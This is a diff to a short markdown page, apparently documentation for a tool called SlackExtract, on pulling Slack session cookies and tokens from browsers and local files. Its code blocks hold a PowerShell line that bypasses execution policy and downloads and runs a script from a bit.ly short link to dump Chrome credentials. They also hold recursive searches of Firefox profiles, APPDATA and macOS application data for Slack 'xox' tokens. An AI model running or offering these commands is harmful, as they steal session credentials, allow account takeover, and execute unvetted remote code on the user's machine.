@@ -1,10 +1,14 @@
 # Obtaining the Browser Session Cookie (dCookie)
 
+## From Chrome on Windows Using Chrome Itself
+
+You can download a [demo video here](https://github.com/clr2of8/SlackExtract/blob/master/imgs/dCookie.mp4?raw=true) showing how to manually extract the *dCookie* value from Chrome via the Chrome Settings menu.
+
 ## From Chrome on Windows using PowerShell
 
 ```powershell -ex b -c "IEX((new-object net.webclient).downloadstring('https://bit.ly/2OMBArT'));Get-ChromeCreds -SlackExtract"```
 
-## From Firefox on Windows
+## From Firefox on Windows using PowerShell
 
 ```(dir -Recurse $env:APPDATA\Mozilla\Firefox\Profiles\ | select-string -ErrorAction Ignore -Pattern "(?<=slack.comd)(.*)(?=.slack.com)").matches.value```
 
@@ -14,7 +18,7 @@
 
 ```grep --colour -Eoair "xox[a-z]-[0-9a-f-]+" ~/Library/Application\ Support 2> /dev/null```
 
-## From Windows cmd.exe
+## From Windows PowerShell
 
 ```(dir -Recurse $env:APPDATA\ | select-string -ErrorAction Ignore -Pattern "xox[a-z]-[0-9a-f-]+" ).matches.value```
 
